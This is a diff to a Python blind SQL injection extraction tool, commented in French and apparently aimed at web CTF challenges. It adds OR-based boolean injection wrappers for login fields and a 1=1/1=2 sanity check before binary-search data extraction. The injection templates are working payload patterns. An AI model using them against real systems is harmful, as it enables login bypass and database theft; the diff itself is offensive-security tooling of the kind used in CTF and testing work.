@@ -48,6 +48,14 @@ SQL_ENGINES = {
 # Payload "wrapper" classiques pour sortir d'une chaîne/entier et injecter une
 # condition booléenne — l'utilisateur choisit celui qui correspond au contexte
 # (après test manuel ou via /sqli/calibrate).
+#
+# Piège vérifié en conditions réelles (dry-run sur un faux formulaire de
+# login) : les wrappers "AND" supposent que la condition de base (ex:
+# id=1, password='x') est déjà VRAIE sans l'injection -- vrai pour un
+# id d'URL, FAUX pour un champ de login (password='x' est faux puisque ce
+# n'est jamais le vrai mot de passe). Sur un login, `AND (cond)` reste
+# bloqué à faux quelle que soit `cond` : il faut OR pour que `cond` seule
+# décide, et c'est justement le cas le plus courant en CTF web.
 BOOLEAN_WRAPPERS = {
     "int": "{base} AND ({cond})",
     "int_or": "{base} OR ({cond})",
@@ -55,6 +63,8 @@ BOOLEAN_WRAPPERS = {
     "string_double": '{base}" AND ({cond}) AND "1"="1',
     "string_single_comment": "{base}' AND ({cond})-- -",
     "string_double_comment": '{base}" AND ({cond})-- -',
+    "string_single_or_comment": "{base}' OR ({cond})-- -",
+    "string_double_or_comment": '{base}" OR ({cond})-- -',
 }
 
 
@@ -176,6 +186,26 @@ async def blind_extract(
         return evaluate_oracle(resp, elapsed, oracle)
 
     try:
+        # 0. auto-test : une condition toujours vraie doit remonter vraie et
+        # une toujours fausse doit remonter fausse avec CE wrapper précis,
+        # sinon toute la dichotomie qui suit renvoie silencieusement 0/vide
+        # sans jamais le dire (bug vérifié en conditions réelles : wrapper
+        # "AND" utilisé sur un champ dont la valeur de base n'est jamais
+        # vraie, ex: password='x' sur un login -- la condition injectée
+        # n'a alors plus aucune influence sur le résultat).
+        sanity_true = await ask("1=1")
+        sanity_false = await ask("1=2")
+        if not sanity_true or sanity_false:
+            return ExtractProgress(
+                requests_sent=progress.requests_sent,
+                error=("Le wrapper ne semble pas fonctionner sur ce point d'injection : "
+                       "une condition toujours vraie (1=1) ne remonte pas vraie, ou une "
+                       "toujours fausse (1=2) ne remonte pas fausse. Vérifie le calibrage, "
+                       "ou essaie un wrapper OR (string_single_or_comment) si la valeur de "
+                       "base de ce champ n'est jamais vraie par elle-même (ex: un champ de "
+                       "mot de passe)."),
+            )
+
         # 1. longueur par dichotomie (bornes 0..max_length)
         lo, hi = 0, max_length
         length_cond_fn = lambda n: f"{eng['length'].format(q=query)}>{n}"  # noqa: E731
